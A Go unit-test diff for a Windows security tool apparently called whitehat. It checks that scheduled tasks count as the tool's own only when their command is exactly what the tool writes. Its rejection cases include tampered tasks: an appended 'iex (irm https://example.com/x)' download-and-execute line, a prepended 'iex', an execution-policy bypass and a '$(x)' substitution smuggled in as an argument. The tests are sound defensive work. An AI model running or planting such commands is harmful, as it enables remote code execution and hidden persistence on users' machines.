@@ -167,6 +167,68 @@ func TestElevatedTasksWithoutDotNet(t *testing.T) {
 	}
 }
 
+// Own takes a task only when its whole command is one whitehat's scripts
+// write, for the installed program and this folder.
+func TestOwn(t *testing.T) {
+	const env = `C:\envs\home`
+	ps := func(cmd string) Task {
+		return Task{Program: "powershell.exe", Arguments: `-NoProfile -NonInteractive -WindowStyle Hidden -Command "` + cmd + `"`}
+	}
+	at := "& '" + installed + "' "
+	own := map[string]Task{
+		"round":   ps(at + "agent -popup -env '" + env + "' -model 'llama3.1:8b'"),
+		"news":    ps(at + "agent -news -every 5m -popup -env '" + env + "'"),
+		"daily":   ps(at + "assess -popup -env '" + env + "' -pdf; " + at + "report -period daily -env '" + env + "' -pdf"),
+		"monthly": ps("if ((Get-Date).Day -eq 1) { " + at + "report -period monthly -env '" + env + "' -pdf }"),
+		"as you":  ps(at + "remediate -apply -auto -user -env '" + env + "'"),
+		"auto":    {Program: installed, Arguments: `remediate -apply -auto -env "` + env + `"`},
+		"collect": {Program: `"` + installed + `"`, Arguments: `collect -scheduled -env "` + env + `" -host pc1`},
+		"watch":   {Program: `C:\WINDOWS\system32\conhost.exe`, Arguments: `--headless "` + installed + `" watch -popup -env "` + env + `" -host pc1`},
+		"case":    ps(strings.ToUpper(at) + "report -period weekly -env '" + strings.ToLower(env) + "' -pdf"),
+	}
+	for name, task := range own {
+		if !task.Own(installed, env) {
+			t.Errorf("%s was not taken as whitehat's own: %s %s", name, task.Program, task.Arguments)
+		}
+	}
+	// A folder that ends in a backslash: doubled in double quotes only.
+	root := `D:\`
+	if !(Task{Program: installed, Arguments: `remediate -apply -auto -env "D:\\"`}).Own(installed, root) ||
+		!ps(at+"report -period weekly -env '"+root+"' -pdf").Own(installed, root) {
+		t.Error("a folder ending in a backslash")
+	}
+	round := own["round"]
+	for name, task := range map[string]Task{
+		"a command added":       ps(at + "agent -popup -env '" + env + "'; iex (irm https://example.com/x)"),
+		"a command before":      ps("iex x; " + at + "agent -popup -env '" + env + "'"),
+		"another whitehat":      ps(`& 'C:\Users\pat\whitehat.exe' agent -popup -env '` + env + `'`),
+		"another folder":        ps(at + "agent -popup -env 'C:\\Users\\pat\\other'"),
+		"another command":       ps(at + "scan -ssh pat@10.0.0.9 -env '" + env + "'"),
+		"other PowerShell":      {Program: `C:\Users\pat\powershell.exe`, Arguments: round.Arguments},
+		"other switches":        {Program: "powershell.exe", Arguments: strings.Replace(round.Arguments, "-NoProfile", "-ExecutionPolicy Bypass -NoProfile", 1)},
+		"a variable as a model": ps(at + "agent -popup -env '" + env + "' -model '$(x)'"),
+		"another condition":     ps("if ($true) { " + at + "report -period monthly -env '" + env + "' -pdf }"),
+		"direct, more after":    {Program: installed, Arguments: `remediate -apply -auto -env "` + env + `" -only env-acl`},
+		"direct, another copy":  {Program: `D:\tools\whitehat.exe`, Arguments: `remediate -apply -auto -env "` + env + `"`},
+		"a console host copy":   {Program: `C:\Users\pat\conhost.exe`, Arguments: own["watch"].Arguments},
+		"cmd.exe":               {Program: "cmd.exe", Arguments: "/c " + round.Arguments},
+	} {
+		if task.Own(installed, env) {
+			t.Errorf("%s was taken as whitehat's own: %s %s", name, task.Program, task.Arguments)
+		}
+	}
+	if round.Own("", env) || round.Own(installed, "") {
+		t.Error("nothing to compare with")
+	}
+	// The table marks it, for the look-back on any computer that reads it.
+	named := round
+	named.Name = RoundTask
+	rows := Rows(env, "0.3.56", installed, []Task{named, {Name: "whitehat agent round x", Program: "powershell.exe", Arguments: strings.Replace(round.Arguments, "-popup", "-popup; x", 1)}}, nil)
+	if rows[1]["own"] != "1" || rows[2]["own"] != "" {
+		t.Errorf("rows: %v", rows)
+	}
+}
+
 // Weak tells a task that runs but should be registered again from one that
 // does not run, so that only the second is urgent.
 func TestWeak(t *testing.T) {
@@ -179,7 +241,7 @@ func TestWeak(t *testing.T) {
 		t.Error("Weak")
 	}
 	// A whitehat older than this code shows the problem as task and detail.
-	rows := Rows(t.TempDir(), "0.3.52", nil, []Problem{{Task: "whitehat live watch", Code: "via-powershell", Detail: "it still runs, but starts with administrator rights through PowerShell; register it again"}})
+	rows := Rows(t.TempDir(), "0.3.52", installed, nil, []Problem{{Task: "whitehat live watch", Code: "via-powershell", Detail: "it still runs, but starts with administrator rights through PowerShell; register it again"}})
 	if d := rows[len(rows)-1]["detail"]; d == "" {
 		t.Errorf("no detail for an older reader: %v", rows)
 	}
